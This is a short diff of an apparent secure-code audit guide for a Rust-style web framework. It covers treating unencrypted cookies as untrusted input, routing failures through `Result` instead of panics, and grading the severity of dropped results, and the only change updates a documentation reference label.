 - **Unencrypted cookies are input**: Treat them like a query parameter: never as proof of identity, role or price
 
@@ -1791,7 +1876,7 @@ pub async fn store(Authenticated(user): Authenticated<User>, Valid(input): Valid
 - **Errors where they belong**: `?` sends failures through Laravel's error rendering and logging; the docs say to "return `Result` errors for failures you anticipate and reserve panics for bugs"
 - **Severity**: A panic on input is Low or Hardening. A dropped `Result` on a write that matters (payments, permissions, audit logs) can be Medium or higher, graded by what the user believes happened
 
-Reference: `<docs>/errors.md` (Panics) · `<docs>/requests.md` (query strings) · Internal: `audit-recon`, `runtime-blocking-work`
+Reference: `<docs>/errors.md` (Panics) · `<docs>/requests.md` (Query string input) · Internal: `audit-recon`, `runtime-blocking-work`
 
 ---
 
